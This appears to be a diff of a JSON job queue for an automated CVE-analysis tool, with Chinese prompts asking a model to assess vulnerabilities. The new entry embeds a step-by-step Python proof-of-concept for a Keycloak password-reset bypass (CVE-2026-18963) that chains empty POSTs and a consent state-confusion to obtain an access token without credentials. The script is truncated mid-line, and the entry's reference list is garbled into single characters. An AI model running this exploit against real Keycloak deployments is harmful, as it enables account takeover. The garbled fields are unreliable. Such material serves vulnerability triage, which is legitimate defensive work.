判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ",
-    "retry_count": 0,
+    "retry_count": 1,
     "max_retries": 5,
     "priority": 2,
     "status": "pending",
-    "error_type": null,
-    "last_error": null,
+    "error_type": "client_error",
+    "last_error": "API返回空结果",
     "created_at": 1798670145.834025,
-    "last_attempt": 0,
-    "next_attempt": 1798670150.6377304,
+    "last_attempt": 1798686973.3906865,
+    "next_attempt": 1798686984.9756699,
     "metadata": {},
     "task_id": "task_CVE-2026-136270_1798670145",
     "required_result_fields": [
@@ -636,5 +636,34 @@
       "repo_url",
       "cve_url"
     ]
+  },
+  {
+    "cve_id": "CVE-2026-18963",
+    "prompt": "\n      请根据以下漏洞信息、搜索结果和漏洞利用代码，生成一份详细的漏洞分析报告，包含有效性分析、投毒风险分析、利用方式、代码分析等内容。请注意以下几点：\n\n    **信息来源：**\n\n    *   **漏洞库信息：**\n        ```\n        {\"cve_id\": \"CVE-2026-18963\", \"sources\": [\"NVD\", \"OSCS\"], \"descriptions\": [\"A flaw was found in the reset-credentials flow of the keycloak-services component, which is the core engine for identity and access management in Red Hat Build of Keycloak. The issue allows an unauthenticated attacker to force the password reset process for any user without needing to click the required email verification link. This can result in the attacker gaining full control over target user accounts by directly setting new credentials.\", \"\\u6807\\u9898: Keycloak reset-credentials\\u5bc6\\u7801\\u91cd\\u7f6e\\u6d41\\u7a0b\\u7ed5\\u8fc7\\u6f0f\\u6d1e\"], \"published_date\": \"2026-08-18T17:16:57.083\", \"last_modified_date\": \"2026-11-13T00:20:15.030\", \"cvss_score\": 9.1, \"severity\": \"CRITICAL\", \"references\": [\"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"5\", \"6\", \"5\", \"1\", \"9\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"5\", \"6\", \"5\", \"2\", \"0\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"5\", \"6\", \"5\", \"2\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"5\", \"6\", \"5\", \"2\", \"4\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"9\", \"9\", \"7\", \"6\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"9\", \"9\", \"7\", \"6\", \"4\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"9\", \"9\", \"7\", \"6\", \"5\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"9\", \"9\", \"7\", \"6\", \"6\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"e\", \"r\", \"r\", \"a\", \"t\", \"a\", \"/\", \"R\", \"H\", \"S\", \"A\", \"-\", \"2\", \"0\", \"2\", \"6\", \":\", \"9\", \"9\", \"7\", \"6\", \"7\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"a\", \"c\", \"c\", \"e\", \"s\", \"s\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"s\", \"e\", \"c\", \"u\", \"r\", \"i\", \"t\", \"y\", \"/\", \"c\", \"v\", \"e\", \"/\", \"C\", \"V\", \"E\", \"-\", \"2\", \"0\", \"2\", \"6\", \"-\", \"1\", \"8\", \"9\", \"6\", \"3\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"b\", \"u\", \"g\", \"z\", \"i\", \"l\", \"l\", \"a\", \".\", \"r\", \"e\", \"d\", \"h\", \"a\", \"t\", \".\", \"c\", \"o\", \"m\", \"/\", \"s\", \"h\", \"o\", \"w\", \"_\", \"b\", \"u\", \"g\", \".\", \"c\", \"g\", \"i\", \"?\", \"i\", \"d\", \"=\", \"2\", \"5\", \"1\", \"1\", \"5\", \"9\", \"5\", \"h\", \"t\", \"t\", \"p\", \"s\", \":\", \"/\", \"/\", \"c\", \"e\", \"r\", \"t\", \"-\", \"p\", \"o\", \"r\", \"t\", \"a\", \"l\", \".\", \"s\", \"i\", \"e\", \"m\", \"e\", \"n\", \"s\", \".\", \"c\", \"o\", \"m\", \"/\", \"p\", \"r\", \"o\", \"d\", \"u\", \"c\", \"t\", \"c\", \"e\", \"r\", \"t\", \"/\", \"h\", \"t\", \"m\", \"l\", \"/\", \"s\", \"s\", \"a\", \"-\", \"5\", \"0\", \"3\", \"8\", \"5\", \"2\", \".\", \"h\", \"t\", \"m\", \"l\"]}\n        ```\n    *   **搜索引擎结果：**\n        ```\n        \n            ## 以下内容是基于此漏洞的搜索结果:\n                [webpage 0 begin] [title] GitHub - prot0tw/Keycloak_CVE-2026-18963_PoC: This repo is poc of cve ...\n [description] This repo is poc of cve-2026-18963. Please use it on legal products (lab, local,...). - prot0tw/Keycloak_CVE-2026-18963_PoC\n [link] https://github.com/prot0tw/Keycloak_CVE-2026-18963_PoC/\n [webpage 0 end]\n[webpage 1 begin] [title] CVE-2026-18963 Impact, Exploitability, and Mitigation Steps | Wiz\n [description] Understand the critical aspects of CVE-2026-18963 with a detailed vulnerability assessment, exploitation potential, affected technologies, and remediation guidance.\n [link] https://www.wiz.io/vulnerability-database/cve/cve-2026-18963\n [webpage 1 end]\n[webpage 2 begin] [title] GitHub - orevim/CVE-2026-18963-PoC: Proof of concept and vulnerability ...\n [description] CVE-2026-18963 A proof of concept and vulnerability checker for the Keycloak reset-credentials flow bypass, with an optional browser component that renders the resulting state in a real Chrome window. The tool is a single file, cve_2026_18963_poc.py, written against the Python standard library.\n [link] https://github.com/orevim/CVE-2026-18963-PoC\n [webpage 2 end]\n[webpage 3 begin] [title] CVE-2026-18963 - Exploits & Severity - Feedly\n [description] A high-severity vulnerability with a CVSS score of 9.1 has been identified in Keycloak, allowing unauthenticated attackers to reset passwords and potentially take control of any account, including those with administrative privileges.\n [link] https://feedly.com/cve/CVE-2026-18963\n [webpage 3 end]\n[webpage 4 begin] [title] CVE-2026-18963: Keycloak Auth Bypass Vulnerability - SentinelOne\n [description] CVE-2026-18963 is an authentication bypass vulnerability in Keycloak. Learn about its impact, affected versions, and mitigation methods.\n [link] https://www.sentinelone.com/vulnerability-database/cve-2026-18963/\n [webpage 4 end]\n\n            \n        ```\n    *   **漏洞利用代码：**\n        ```\n        /tmp/53d0e096b54b3eb0df48eee29dbf2028/CVE-2026-18963 + consent state-confusion.py\n---\n#!/usr/bin/env python3\n# CVE-2026-18963 + consent state-confusion -> access_token (no password / no TOTP).\n# Prints everything to stdout (no files written).\n# Usage: python3 cve_consent_en.py --username boy.ansdica@ag-it.com\nimport argparse, base64, hashlib, html, json, re, secrets, sys, time, urllib.parse\nimport requests\n\nBASE = \"(url)\"\nREALM = \"/realms/(realms)\"\nCLIENT_ID = \"(client_id\"\nREDIRECT = \"(url/cb)\"\nAPI = \"(api/application)\"\n\n\ndef b64u(b: bytes) -> str:\n    return base64.urlsafe_b64encode(b).rstrip(b\"=\").decode()\n\n\ndef qs(url: str) -> dict:\n    return {k: v[0] for k, v in urllib.parse.parse_qs(urllib.parse.urlparse(url).query).items()}\n\n\ndef get_action(page: str, form_id: str) -> str:\n    for pat in (r'<form[^>]*id=\"%s\"[^>]*action=\"([^\"]+)\"' % re.escape(form_id),\n                r'<form[^>]*action=\"([^\"]+)\"[^>]*id=\"%s\"' % re.escape(form_id)):\n        m = re.search(pat, page)\n        if m:\n            return html.unescape(m.group(1))\n    sys.exit(f\"[-] form {form_id} not found\")\n\n\nparser = argparse.ArgumentParser(description=\"CVE-2026-18963 + consent state-confusion PoC (prints token)\")\nparser.add_argument(\"--username\", required=True, help=\"account you own in the (\"realm_name\") realm\")\nparser.add_argument(\"--delay\", type=float, default=2.0, help=\"delay between steps in seconds\")\nparser.add_argument(\"--user-agent\", default=\"curl/7.88.1\")\nparser.add_argument(\"--no-api\", action=\"store_true\", help=\"skip the Target API check\")\nargs = parser.parse_args()\n\nS = requests.Session()\nS.headers[\"User-Agent\"] = args.user_agent\n\n\ndef show(tag: str, r: requests.Response, extra: str = \"\") -> None:\n    print(f\"{tag} HTTP {r.status_code} len={len(r.content)} {extra}\".rstrip())\n\n\nverifier = b64u(secrets.token_bytes(32))\nchallenge = b64u(hashlib.sha256(verifier.encode()).digest())\n\n# Step 0: authorize (PKCE S256) -> login page -> reset-credentials link\nauthz = BASE + REALM + \"/protocol/openid-connect/auth?\" + urllib.parse.urlencode({\n    \"client_id\": CLIENT_ID, \"response_type\": \"code\", \"scope\": \"openid\",\n    \"redirect_uri\": REDIRECT, \"state\": \"st\" + secrets.token_hex(4),\n    \"nonce\": \"n\" + secrets.token_hex(4),\n    \"code_challenge\": challenge, \"code_challenge_method\": \"S256\"})\nr = S.get(authz, timeout=30)\nshow(\"[0] GET authorize\", r)\nm = re.search(r'href=\"([^\"]*reset-credentials[^\"]*)\"', r.text)\nif not m:\n    sys.exit(\"[-] reset-credentials link not found (F5 JS challenge? blocked?)\")\nreset_url = html.unescape(m.group(1))\np = qs(reset_url)\ntab_id, client_data = p.get(\"tab_id\"), p.get(\"client_data\")\nprint(f\"    tab_id={tab_id} client_data={'yes' if client_data else 'NO'}\")\ntime.sleep(args.delay)\n\n# Step a: GET reset link -> kc-reset-password-form\nr = S.get(BASE + reset_url if reset_url.startswith(\"/\") else reset_url, timeout=30)\nshow(\"[a] GET reset link\", r)\nact1 = get_action(r.text, \"kc-reset-password-form\")\nex1 = qs(act1).get(\"execution\")\nprint(f\"    execution={ex1}\")\ntime.sleep(args.delay)\n\n# Step b: POST tryAnotherWay=on -> select-authenticator screen\nr = S.post(act1, data={\"tryAnotherWay\": \"on\"}, timeout=30)\nshow(\"[b] POST tryAnotherWay=on\", r)\nact2 = get_action(r.text, \"kc-select-credential-form\")\nprint(f\"    execution={qs(act2).get('execution')}\")\ntime.sleep(args.delay)\n\n# Step c: POST username -> reset email is sent (never clicked)\nr = S.post(act2, data={\"username\": args.username}, timeout=30)\nshow(\"[c] POST username\", r, f\"email_sent={'receive an email' in r.text.lower()}\")\ntime.sleep(args.delay)\n\n# Step d (KEY): re-GET the ORIGINAL reset link (no session_code) -> vulnerable re-render\nr = S.get(BASE + reset_url if reset_url.startswith(\"/\") else reset_url, timeout=30)\nshow(\"[d] re-GET reset link (re-render)\", r)\nact6 = get_action(r.text, \"kc-select-credential-form\")\nex6 = qs(act6).get(\"execution\")\nprint(f\"    execution={ex6}  (must differ from {ex1})\")\ntime.sleep(args.delay)\n\n# Step e (EXPLOIT): POST empty body -> 302 required-action\nr = S.post(act6, data={}, allow_redirects=False, timeout=30)\nloc = r.headers.get(\"Location\", \"\")\nshow(\"[e] POST empty body\", r)\nprint(f\"    Location={loc}\")\nif \"required-action\" not in loc:\n    sys.exit(\"[-] no required-action redirect -> build patched or state mismatch\")\ntime.sleep(args.delay)\n\n# Show the required-action page (UPDATE_PASSWORD form or CONFIGURE_TOTP)\nr = S.get(loc, timeout=30)\nshow(\"    GET required-action\", r)\nprint(f\"    password_form={'kc-passwd-update-form' in r.text} totp={'totpSecret' in r.text or 'login-login-config-totp' in r.text}\")\ntime.sleep(args.delay)\n\n# Step f (EXPLOIT): consent state-confusion - empty POST, NO session_code\nconsent = BASE + REALM + \"/login-actions/consent?\" + urllib.parse.urlencode({\n    \"client_id\": CLIENT_ID, \"tab_id\": tab_id, \"client_data\": client_data or \"\"})\nr = S.post(consent, data={}, allow_redirects=False, timeout=30)\ncl = r.headers.get(\"Location\", \"\")\nshow(\"[f] POST consent (empty body, no session_code)\", r)\nprint(f\"    Location={cl}\")\ncode \n        ```\n\n    **你的角色：** 你是一名专业的网络安全分析师，擅长分析CVE漏洞信息。\n\n    **任务：**\n\n    1.  **CVE有效性：** 分析此CVE是否为真实存在的有效漏洞。请综合考虑CVE编号格式、漏洞描述的完整性、参考链接的存在、漏洞的技术细节等因素。\n    2.  **POC有效性：** 判断提供的POC代码是否有效，是否能实际利用此漏洞，并分析其有效性。\n    3.  **投毒风险：** 分析POC代码内容,判断此仓库中是否存在作者隐藏的投毒代码,分析结果使用百分比。务必不要把POC验证的后门代码判定为投毒代码。\n    4.  **利用方式：** 详细分析并总结漏洞的利用方式，包括攻击步骤、所需条件等。\n    5.  **代码分析：** 详细分析POC代码的工作原理、关键组件和执行流程。\n    6.  **排序优先级:** 搜索引擎结果 >  漏洞利用代码 > 漏洞库信息\n    7.  **输出内容:** 务必使用中文\n    8.  **markdown内容:** 务必使用markdown格式，包含以下部分：\n        - 漏洞概述\n        - 有效性分析\n        - 投毒风险分析\n        - 利用方式\n        - 代码分析\n    **输出格式：**  你**必须**严格按照以下 **JSON** 格式输出，**不要包含任何额外的文字、说明或前缀/后缀**。JSON中的**所有键和字符串类型的值必须使用双引号**。请务必对特殊字符进行转义。\n\n    **示例JSON:**```json\n    {\n        \"name\": \"CVE-2023-12345-ExampleApp-SQL注入\",\n        \"type\": \"SQL注入\",\n        \"app\": \"ExampleApp\", \n        \"risk\": \"高危，可能导致数据泄露和远程代码执行\",\n        \"version\": \"<= 1.0\",\n        \"condition\": \"需要网络访问和数据库端口开放\",\n        \"poc_available\": \"是\",\n        \"poison\": \"90%\",\n        \"cve_valid\": \"是\",\n        \"markdown\": \"# 漏洞概述\n\n该漏洞存在于ExampleApp的登录模块,攻击者可以通过构造恶意的SQL语句绕过身份验证...\n\n## 有效性分析\n\n根据CVE编号格式、漏洞描述的完整性、参考链接的存在等因素，该CVE是真实有效的...\n\n## 投毒风险分析\n\n该仓库存在较高的投毒风险，主要原因是...\n\n## 利用方式\n\n1.  攻击者需要网络访问权限\n2.  构造恶意的SQL语句\n3.  发送到目标系统\n4.  绕过身份验证，获取系统访问权限\n\n## 代码分析\n\n主要代码组件包括：\n- `exploit.py`: 主漏洞利用脚本\n- `payloads.py`: 包含各种SQL注入payload\n- `utils.py`: 辅助工具函数\n\n代码执行流程：\n1.  连接到目标数据库\n2.  构造恶意SQL语句\n3.  发送到目标系统\n4.  解析响应，获取敏感信息\n\",\n        \"repo_name\": \"example/repo\",\n        \"repo_url\": \"https://github.com/example/repo\",\n        \"cve_url\": \"https://cve.mitre.org/cgi-bin/cvename.cgi?name=CVE-2023-12345\"\n    }\n        ,
+    "retry_count": 1,
+    "max_retries": 5,
+    "priority": 2,
+    "status": "pending",
+    "error_type": "client_error",
+    "last_error": "API返回空结果",
+    "created_at": 1798686978.7412884,
+    "last_attempt": 1798686983.7459674,
+    "next_attempt": 1798686992.139534,
+    "metadata": {},
+    "task_id": "task_CVE-2026-18963_1798686978",
+    "required_result_fields": [
+      "poc_available",
+      "condition",
+      "fix",
+      "risk_level",
+      "summary",
+      "attack_vector",
+      "affected_component",
+      "poison",
+      "markdown",
+      "repo_name",
+      "repo_url",
+      "cve_url"
+    ]
   }
-]
+]]
